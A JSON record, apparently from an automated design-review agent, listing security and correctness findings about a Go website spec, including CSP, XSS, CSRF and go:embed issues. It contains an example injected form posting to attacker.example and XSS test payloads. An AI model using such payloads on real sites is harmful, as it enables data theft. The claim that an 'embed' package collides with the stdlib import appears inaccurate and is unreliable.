@@ -1,0 +1,92 @@
+{
+  "State": "super-design/super-roast/super-roast-extra-scout/RoastScoutRun",
+  "Output": {
+    "findings": [
+      {
+        "claim": "The CSP `default-src 'self'` directive does not restrict `form-action`, which has no `default-src` fallback — any injected form can POST to an arbitrary external origin.",
+        "location": "Requirement baseline B7: \"Security headers on every response, including static files, 404s and redirects: Content-Security-Policy: default-src 'self'\". The CSP is specified with only `default-src 'self'` and no explicit `form-action` directive.",
+        "category": "domain:web",
+        "external": true,
+        "evidence": "MDN documents that `form-action` has no `default-src` fallback (\"No. Not setting this allows anything\" — https://developer.mozilla.org/en-US/docs/Web/HTTP/Reference/Headers/Content-Security-Policy/form-action). The specified CSP `default-src 'self'` therefore leaves form targets completely unrestricted. An injected `\u003cform action=\"https://attacker.example/collect\" method=\"post\"\u003e` would not be blocked by this CSP. The Markdown renderer (D2) returns `template.HTML`, which bypasses `html/template` escaping — if the custom converter has any HTML-injection bug, the gap in `form-action` means a resulting injected form can exfiltrate data.",
+        "kind": "GAP"
+      },
+      {
+        "claim": "The Markdown renderer returns `template.HTML`, instructing `html/template` to bypass all contextual escaping — the entire XSS defense rests on the correctness of a hand-written ~150-line converter with no stated escape coverage.",
+        "location": "Component contracts → Handler → Markdown: \"markdown.Render(input string) template.HTML converts a Markdown string to HTML-safe output for {{.}} in templates.\" and D2 decision: \"A — minimal line-by-line converter in internal/markdown.\"",
+        "category": "domain:web",
+        "external": true,
+        "evidence": "Per Semgrep and OWASP Go-SCP (https://semgrep.dev/docs/cheat-sheets/go-xss), `template.HTML` is flagged as an unsafe type that disables `html/template`'s auto-escaping. The spec explicitly wires the Markdown output through `template.HTML` and then into templates via `{{.}}`, meaning any unescaped HTML in the rendered output will be served verbatim. The converter only handles four constructs (headings, paragraphs, links, emphasis) — any Markdown edge case (nested emphasis, link titles with quotes, backtick escapes, raw HTML in Markdown) that the converter mishandles becomes a direct XSS vector. The test strategy covers \"headings, paragraphs, bold, italic, links, mixed content, empty input, edge cases\" but does not enumerate what edge cases are tested.",
+        "kind": "UNVERIFIED-ASSUMPTION",
+        "spike": "Question: What happens when the Markdown body contains raw HTML tags (`\u003cscript\u003ealert(1)\u003c/script\u003e`), or the four constructs in unusual nesting (`**bold *italic***`), or link URLs containing `javascript:`? Cheapest test: Feed the converter a Markdown body containing `\u003cimg src=x onerror=alert(1)\u003e` and verify the output is fully escaped. Kill criteria: If any HTML tag or attribute passes through unescaped, the converter is not HTML-safe and `template.HTML` is inappropriate."
+      },
+      {
+        "claim": "The naive double-submit cookie CSRF pattern is bypassable via cookie injection from sibling subdomains, DNS takeover, or plaintext HTTP cookie overwriting — the spec uses this pattern with no hardening attributes (`__Host-` prefix, `SameSite`, `HttpOnly`).",
+        "location": "D3 — CSRF protection: \"Decision: A — double-submit cookie pattern.\" and CSRF flow: \"Sets `csrf_token=\u003ctoken\u003e` as a session cookie (no expiry). Passes the token to the template as a hidden field value.\"",
+        "category": "domain:web",
+        "external": true,
+        "evidence": "OWASP CSRF Prevention Cheat Sheet (https://cheatsheetseries.owasp.org/cheatsheets/Cross-Site_Request_Forgery_Prevention_Cheat_Sheet.html) explicitly warns: \"The Naive Double-Submit Cookie pattern is bypassable by an attacker who can write cookies on the target domain (e.g., via a vulnerable sibling subdomain, DNS takeover, or plaintext-HTTP cookie injection on a non-__Host- cookie).\" The spec sets `csrf_token` as a plain cookie with no `__Host-` prefix, no `SameSite` attribute, no `HttpOnly` flag, no `Secure` flag, and no `Domain` or `Path` restriction. Since F2 confirms the server runs on plain HTTP, cookie injection over the network is additionally possible (no TLS integrity). The spec's rationale asserts \"An attacker on a different origin cannot read or set the cookie\" — this is true for same-origin reads but false for cookie injection via subdomains or unencrypted transport.",
+        "kind": "UNVERIFIED-ASSUMPTION"
+      },
+      {
+        "claim": "The spec incorrectly claims POSIX guarantees atomicity of `O_APPEND` writes up to `PIPE_BUF` on regular files — `PIPE_BUF` atomicity applies only to pipes and FIFOs, not regular files; for regular files POSIX explicitly declines to specify concurrent-write behavior.",
+        "location": "D10 — Message storage: \"O_APPEND writes of a single \\n-terminated line are atomic on POSIX (the kernel guarantees it for writes up to PIPE_BUF, typically 4096 bytes).\"",
+        "category": "domain:web",
+        "external": true,
+        "evidence": "POSIX (https://pubs.opengroup.org/onlinepubs/9699919799/functions/write.html) states: \"This volume of POSIX.1-2008 does not specify behavior of concurrent writes to a file from multiple processes. Applications should use some form of concurrency control.\" The `PIPE_BUF` atomicity guarantee is scoped to pipes and FIFOs only: \"Write requests of {PIPE_BUF} bytes or less shall not be interleaved with data from other processes doing writes on the same pipe.\" While `O_APPEND` guarantees the offset is set atomically before each write, the write operation itself can still be partial or interleaved on some filesystems (particularly NFS, as documented in linked StackOverflow discussion). The spec's secondary reasoning — \"a single-process Go HTTP server serialises handlers through the runtime scheduler\" — is correct that goroutine preemption won't split a `write()` syscall, but the POSIX claim itself is technically inaccurate and would mislead anyone reasoning about multi-process deployments.",
+        "kind": "UNVERIFIED-ASSUMPTION"
+      },
+      {
+        "claim": "The `embed/` directory layout is ambiguous about where `//go:embed` directives live — `go:embed` can only embed files at or below the directive's own package directory, so directives in `cmd/harbor/main.go` cannot reach `../../embed/templates` or `../../embed/static`.",
+        "location": "Package layout showing `embed/templates/` and `embed/static/` as top-level directories, with `cmd/harbor/main.go` as the entry point. D4 decision: \"A — embed for both templates and static files.\" The spec notes \"embed/templates and embed/static are embedded into the binary via //go:embed directives\" but never states which package contains those directives.",
+        "category": "domain:web",
+        "external": false,
+        "evidence": "Go's `embed` package documentation states: \"The //go:embed directive accepts paths relative to the directory containing the Go source file.\" If the directives are in `cmd/harbor/main.go`, the paths `embed/templates` and `embed/static` would resolve relative to `cmd/harbor/`, which contains no such subdirectories. The spec needs either (a) a `.go` file in the module root or the `embed/` directory with the directives, or (b) the `embed/` directory moved inside `cmd/harbor/`, or (c) an explicit statement about which package owns the directives. Without this, the embed path is broken by default.",
+        "kind": "GAP"
+      },
+      {
+        "claim": "The date format for event front matter is never specified — sorting 'by date descending' requires a parseable date string, but no format (ISO 8601, YYYY-MM-DD, etc.) is defined, so the parser and event authors may use incompatible formats.",
+        "location": "D9 — Event front matter parsing: \"Simple line-by-line parser. Split at —, parse key: value pairs in the front matter block, treat the rest as body.\" The Date field is listed as a front-matter key but its format is never constrained.",
+        "category": "domain:web",
+        "external": false,
+        "evidence": "The spec's Event abstraction (Key Abstractions section) says events have a `date` field and are sorted \"by date descending,\" but no date format is specified anywhere in the design. The front-matter parser D9 says it reads `key: value` lines and the Event abstraction says the parser \"hides the file format,\" but a string `date: 2024-01-15` and `date: January 15, 2024` and `date: 01/15/2024` would all parse as strings but sort differently. The test strategy for `internal/event/event_test.go` lists \"date sorting\" as a test but cannot verify correctness without a defined format.",
+        "kind": "GAP"
+      },
+      {
+        "claim": "The event slug derivation from filename is unspecified — the spec says the slug is 'constructed from the filename' but never defines the transformation (strip extension only? case normalization? character whitelist?), leaving the URL-space for `/events/{slug}` undefined.",
+        "location": "Key abstractions → Event: \"constructing a `slug` from the filename.\" D6 — URL routing: \"The 404 for unknown event slugs is handled inside the handler (lookup fails → serve the site's 404 page).\"",
+        "category": "domain:web",
+        "external": false,
+        "evidence": "The Event abstraction states the package 'Hides: the file format (front matter delimiters, key-value line parsing), the on-disk layout (content/events/), and the sort order' — but does not say it hides slug construction. The handler routes on `/events/{slug}` and looks up events by slug, so the slug's character set directly affects URL validity. If a file is named `My Great Event!.md`, what is the slug? `my-great-event`? `My%20Great%20Event%21`? `My Great Event!`? Without a spec, the Go 1.22 `{slug}` wildcard will capture whatever the URL contains, and the lookup may fail for characters that differ between the filename-derived slug and the URL-encoded form.",
+        "kind": "GAP"
+      },
+      {
+        "claim": "The `go:generate` step for cache-busting uses `sha256sum`, a GNU coreutils command not available on macOS (uses `shasum -a 256`) or Windows, making the build step platform-dependent despite the spec not declaring a platform constraint.",
+        "location": "D5 — Static file cache busting: \"The generate step (sha256sum static/site.css | cut -c1-16) produces a short hex digest written as a Go constant.\"",
+        "category": "domain:web",
+        "external": true,
+        "evidence": "`sha256sum` is a GNU coreutils utility not present by default on macOS (which provides `shasum -a 256`) or Windows. The spec describes the build workflow as \"go generate ./... then go build\" — a documented step — but the generate command will fail on non-GNU platforms unless the user installs coreutils or rewrites the generate directive. The fallback to `?v=dev` when the constant is empty mitigates the runtime impact (the site still works), but the build itself would fail or the hash would never be generated, meaning every build on macOS/Windows would serve `?v=dev` and lose cache-busting.",
+        "kind": "UNVERIFIED-ASSUMPTION",
+        "spike": "Question: Can the hash be computed with a pure-Go `go:generate` command instead? Cheapest test: Replace `sha256sum | cut` with a small Go program run via `go run` in the generate directive that reads and hashes the file. Kill criteria: If the pure-Go approach exceeds complexity budget (it shouldn't — it's ~10 lines), stick with the platform dependency but document it."
+      },
+      {
+        "claim": "The `embedded/` package directory name `embed` shadows Go's `embed` standard library package — any `.go` file in that directory that imports `embed` from the stdlib will have a name collision.",
+        "location": "Package layout showing `embed/` as a top-level directory containing `templates/` and `static/` subdirectories.",
+        "category": "domain:web",
+        "external": false,
+        "evidence": "Go does not allow a package to have the same name as a standard library package it imports. If a `.go` file is placed in the `embed/` directory (as would be needed to hold the `//go:embed` directives — see finding about embed path ambiguity), its package would likely be named `embed` by convention. Any `import \"embed\"` in that file would then refer to itself, not the stdlib. The alternative — naming the package something else — would mean `import \"harbornotes/embed\"` imports a package named differently from its directory, which is legal but confusing. Either way, naming a directory `embed` when using the `embed` stdlib package creates a collision risk.",
+        "kind": "GAP"
+      },
+      {
+        "claim": "The plain-text 500 fallback when 'the template itself fails' violates requirement B5 (the 500 response must use the shared base layout) and would bypass the site's security headers unless the handler explicitly sets them.",
+        "location": "Key abstractions → Templates errors: \"a render error at request time returns HTTP 500 via the recovery middleware if a panic escapes, or logs and writes a plain-text 500 if the template itself fails.\" Requirement B5: \"shared base layout with header/nav (current-section highlight)/footer used by every page including 404 and 500.\"",
+        "category": "domain:web",
+        "external": false,
+        "evidence": "Requirement B5 mandates the shared layout on 'every page including 404 and 500.' The Templates abstraction's error contract says that when the template itself fails, the response is 'plain-text 500' — no layout, no nav, no footer. This directly contradicts B5. While 'the template itself fails' implies the 500 template is also unavailable (making B5 impossible to satisfy), the spec does not acknowledge this contradiction or specify what minimum response structure (security headers, status code, content type) the plain-text path must provide. The recovery middleware sets the status and security headers before the handler runs, so headers should be present, but this is an implicit coupling not stated in the error contract.",
+        "kind": "GAP"
+      }
+    ]
+  },
+  "Run": "superdesign-f1f1e04f1b22",
+  "Seq": 408,
+  "Instance": "Design#1/DesignRoast#1/RoastExtraScouts[domain:web]"
+}
